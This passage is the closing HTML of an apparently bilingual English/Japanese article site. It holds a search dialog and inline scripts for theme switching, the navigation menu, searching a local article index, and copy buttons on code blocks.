data-index="/search.json"><div class="search-box"><svg xmlns="http://www.w3.org/2000/svg" width="21" height="21" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="lucide lucide-search" aria-hidden="true"><path d="m21 21-4.34-4.34"></path><circle cx="11" cy="11" r="8"></circle></svg><input autofocus type="search" aria-label="Keyword" placeholder="Title, description or tag"><form method="dialog"><button class="icon-button" aria-label="Close"><svg xmlns="http://www.w3.org/2000/svg" width="22" height="22" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="lucide lucide-x" aria-hidden="true"><path d="M18 6 6 18"></path><path d="m6 6 12 12"></path></svg></button></form></div><p class="search-status" role="status"></p><div class="results"></div></dialog><script type="module">var e=document.documentElement,t=document.querySelector(`.theme`);t.setAttribute(`aria-pressed`,String(e.dataset.theme===`dark`)),t.onclick=()=>{e.dataset.theme=e.dataset.theme===`dark`?`light`:`dark`,t.setAttribute(`aria-pressed`,String(e.dataset.theme===`dark`));try{localStorage.setItem(`theme`,e.dataset.theme)}catch{}};var n=document.querySelector(`.nav-toggle`),r=document.querySelector(`nav`);function i(e){r.classList.toggle(`open`,e),n.setAttribute(`aria-expanded`,String(e))}n.onclick=()=>i(!r.classList.contains(`open`)),document.addEventListener(`click`,e=>{e.target instanceof Node&&!n.contains(e.target)&&i(!1)});var a=document.querySelector(`#search`),o=a.querySelector(`input`),s=a.querySelector(`.results`),c=a.querySelector(`.search-status`),l=e.lang===`en`,u,d=e=>e.normalize(`NFKC`).toLowerCase();function f(){if(!u)return;let e=d(o.value).trim().split(/\s+/),t=u.filter(t=>{let n=d([t.title,t.description,...t.tags].join(` `));return e.every(e=>n.includes(e))});c.textContent=l?`${t.length} results`:`${t.length} 件の記事`,s.replaceChildren(...t.map(e=>{let t=document.createElement(`a`);t.href=e.url,t.textContent=e.title;let n=document.createElement(`small`);return n.textContent=[e.date,...e.tags].join(` · `),t.append(n),t})),s.scrollTop=0}async function p(){if(i(!1),a.showModal(),o.focus(),!u){c.textContent=l?`Loading…`:`読み込み中…`;try{let e=await fetch(a.dataset.index);if(!e.ok)throw Error();u=await e.json(),f()}catch{c.textContent=l?`Could not load the article index.`:`記事を読み込めませんでした。`}}}document.querySelector(`.search-opener`).onclick=p,a.addEventListener(`click`,e=>{e.target===a&&a.close()}),o.oninput=f,o.onkeydown=e=>{e.key===`Enter`&&!e.isComposing&&s.querySelector(`a`)?.click()},document.addEventListener(`keydown`,e=>{e.key===`Escape`&&i(!1),e.key!==`/`||a.open||e.ctrlKey||e.metaKey||e.target instanceof HTMLElement&&e.target.closest(`input, textarea, select, [contenteditable]`)||(e.preventDefault(),p())});</script></body></html><script type="module">document.querySelectorAll(`.prose pre`).forEach(e=>{let t=document.createElement(`button`),n=document.documentElement.lang===`en`,r=n?`Copy`:`コピー`;t.textContent=r,t.onclick=async()=>{try{await navigator.clipboard.writeText(e.querySelector(`code`)?.textContent||``),t.textContent=n?`Copied`:`コピーしました`}catch{t.textContent=n?`Copy failed`:`コピーできませんでした`}setTimeout(()=>t.textContent=r,1800)};let i=document.createElement(`div`);i.className=`code-block`,e.replaceWith(i),i.append(t,e)});</script>
